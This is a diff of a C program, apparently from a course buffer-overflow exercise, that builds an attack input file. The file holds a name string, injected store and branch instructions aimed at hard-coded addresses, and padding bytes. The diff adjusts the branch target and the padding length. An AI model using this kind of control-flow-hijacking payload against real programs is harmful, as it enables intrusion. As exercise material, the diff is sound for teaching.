@@ -14,7 +14,7 @@ int main() {
     unsigned long branchCode;
     unsigned long targetAddr = 0x420064;
     int buffer;
-    char name[] = "Vince   Rash";
+    char name[] = "Vince & Rash";
 
     psFile = fopen("dataA", "w");
 
@@ -29,10 +29,10 @@ int main() {
     storeCode = MiniAssembler_strb(1, 0);
     fwrite(&storeCode, sizeof(unsigned long), 1, psFile);
 
-    branchCode = MiniAssembler_b(0x40089c, 0x42007d);
+    branchCode = MiniAssembler_b(0x40089c, 0x420071);
     fwrite(&branchCode, sizeof(unsigned long), 1, psFile);
 
-    for (buffer = 45; buffer < 48; buffer++) {
+    for (buffer = 28; buffer < 48; buffer++) {
         fputc('A', psFile);
     }
 
